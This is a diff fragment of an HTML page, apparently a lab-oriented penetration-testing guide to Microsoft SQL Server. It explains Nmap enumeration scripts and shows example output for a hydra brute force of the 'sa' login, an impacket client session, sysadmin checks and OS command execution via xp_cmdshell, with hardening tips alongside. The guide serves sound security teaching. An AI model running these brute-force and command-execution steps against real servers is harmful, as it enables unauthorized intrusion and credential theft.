+  <tr><td><code>Post-SP patches applied: false</code></td><td>No updates were applied after the release. Often a sign of a server that is not patched.</td></tr>
+  <tr><td><code>Target_Name, NetBIOS, DNS names: SQL-01</code></td><td>The Windows computer name and domain. Useful for mapping the network.</td></tr>
+  <tr><td><code>Product_Version: 10.0.17763</code></td><td>The Windows build underneath (Windows Server 2019 / Windows 10 1809 family).</td></tr>
+  <tr><td><code>DAC port: 1434 (connection failed)</code></td><td>The emergency admin port (Dedicated Admin Connection) is not reachable from here.</td></tr>
+  <tr><td><code>Instance name: MSSQLSERVER</code></td><td>The default instance. Named instances, like <code>SQLEXPRESS</code>, have their own names and ports.</td></tr>
+  <tr><td><code>Clustered: false</code></td><td>A single server, not a failover cluster.</td></tr>
+</table>
+<div class="note"><span class="lbl">Why some scripts are silent</span>The scripts <code>ms-sql-empty-password</code>, <code>ms-sql-xp-cmdshell</code>, <code>ms-sql-config</code>, <code>ms-sql-tables</code>, <code>ms-sql-hasdbaccess</code> and <code>ms-sql-dump-hashes</code> only print when they find something. The empty <code>sa</code> password did not work, and the rest need a valid login. Silent does not mean safe. Retest with a valid login.</div>
+<p>The script arguments tell the scripts how to connect: <code>mssql.username=sa</code> is the account to use, <code>mssql.password=</code> is an empty password, <code>mssql.instance-name=MSSQLSERVER</code> is the default instance, and <code>mssql.instance-port=1433</code> is the port. <code>-sV</code> detects the version, and <code>-p 1433</code> checks only that port.</p>
+
+<h4>What each script does</h4>
+<table>
+  <tr><th>Script</th><th>What it does</th><th>Needs a login?</th></tr>
+  <tr><td><code>ms-sql-info</code></td><td>Reads the version, instance name, ports and named pipes</td><td>No</td></tr>
+  <tr><td><code>ms-sql-empty-password</code></td><td>Tries the <code>sa</code> account with an empty password. Prints a finding only if it works</td><td>No (it tests one login)</td></tr>
+  <tr><td><code>ms-sql-xp-cmdshell</code></td><td>Checks whether <code>xp_cmdshell</code> is enabled, which lets SQL run OS commands</td><td>Yes</td></tr>
+  <tr><td><code>ms-sql-config</code></td><td>Shows the server settings (the <code>sp_configure</code> values), such as whether <code>xp_cmdshell</code> is on</td><td>Yes</td></tr>
+  <tr><td><code>ms-sql-ntlm-info</code></td><td>Gets the Windows computer, domain and build names from the NTLM handshake</td><td>No</td></tr>
+  <tr><td><code>ms-sql-tables</code></td><td>Lists the tables in each database</td><td>Yes</td></tr>
+  <tr><td><code>ms-sql-hasdbaccess</code></td><td>Lists the databases the login is allowed to use</td><td>Yes</td></tr>
+  <tr><td><code>ms-sql-dac</code></td><td>Checks the Dedicated Admin Connection (port 1434), an emergency admin channel for DBAs</td><td>No</td></tr>
+  <tr><td><code>ms-sql-dump-hashes</code></td><td>Dumps the password hashes of SQL logins. Works only with sysadmin rights. Lab use only</td><td>Yes, and sysadmin</td></tr>
+</table>
+
+<h4>hydra -l sa -P passwords.txt mssql://10.129.201.248 -t 4 (example)</h4>
+<pre><code>[1433][mssql] host: 10.129.201.248   login: sa   password: Password123
+1 of 1 target successfully completed, 1 valid password found</code></pre>
+<ul>
+  <li><b>[1433][mssql]</b>: port 1433, service MSSQL.</li>
+  <li><b>login: sa</b>: the super-admin account was guessed. Disable or rename <code>sa</code> to block this.</li>
+</ul>
+
+<h4>impacket-mssqlclient sa:'Password123'@10.129.201.248 (example)</h4>
+<pre><code>Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Encryption required, switching to TLS
+[*] INFO(SQL-01): Line 1: Changed database context to 'master'.
+[*] INFO(SQL-01): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server (150 7208)
+[!] Press help for extra shell commands
+SQL (sa  dbo@master)&gt;</code></pre>
+<ul>
+  <li><b>[*]</b>: information from the client. <b>[!]</b>: a tip from the tool.</li>
+  <li><b>Changed database context to 'master'</b>: you start in the <code>master</code> database.</li>
+  <li><b>SQL (sa dbo@master)&gt;</b>: the prompt shows the login (<code>sa</code>), your role (<code>dbo</code>) and the current database.</li>
+</ul>
+
+<h4>SELECT @@version; (example)</h4>
+<pre><code>Microsoft SQL Server 2019 (RTM) - 15.0.2000.5 (X64)</code></pre>
+<ul><li>The full version string. It matches what Nmap reported.</li></ul>
+
+<h4>SELECT name FROM sys.databases; (example)</h4>
+<pre><code>name
+------
+master
+tempdb
+model
+msdb
+webapp</code></pre>
+<ul>
+  <li><b>master, tempdb, model, msdb</b>: the system databases from the table above.</li>
+  <li><b>webapp</b>: a custom application database. Start here.</li>
+</ul>
+
+<h4>SELECT IS_SRVROLEMEMBER('sysadmin'); (example)</h4>
+<pre><code>-----------
+1</code></pre>
+<ul>
+  <li><b>1</b> means yes, you are a sysadmin. <b>0</b> means no.</li>
+  <li>Only a sysadmin can turn on <code>xp_cmdshell</code>.</li>
+</ul>
+
+<h4>EXEC xp_cmdshell 'whoami'; (example, after enabling it)</h4>
+<pre><code>output
+------------------------------
+nt service\mssqlserver</code></pre>
+<ul>
+  <li><b>output</b>: the result of the OS command, returned as rows.</li>
+  <li><b>nt service\mssqlserver</b>: the account that runs SQL Server. If it runs as a low-privilege service account, the damage is limited. If it runs as SYSTEM or an admin, the risk is much higher. Run SQL Server as a low-privilege account.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
